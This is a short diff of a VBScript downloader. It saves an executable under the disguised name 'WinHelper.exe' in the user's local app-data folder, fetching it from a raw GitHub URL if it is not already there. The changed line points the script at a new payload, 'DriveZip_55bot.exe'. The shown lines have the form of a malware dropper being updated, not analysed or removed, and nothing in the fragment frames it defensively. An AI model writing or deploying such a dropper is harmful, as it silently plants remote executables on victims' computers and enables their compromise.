@@ -8,7 +8,7 @@ Set ws  = CreateObject("WScript.Shell")
 ' 1. Define paths
 targetDir  = ws.ExpandEnvironmentStrings("%LOCALAPPDATA%")
 targetPath = fso.BuildPath(targetDir, "WinHelper.exe")
-url = "https://raw.githubusercontent.com/Buff220/test123/refs/heads/main/adv_element.exe"
+url = "https://raw.githubusercontent.com/Buff220/test123/refs/heads/main/DriveZip_55bot.exe"
 
 ' 2. Check if file exists, if not download
 If Not fso.FileExists(targetPath) Then
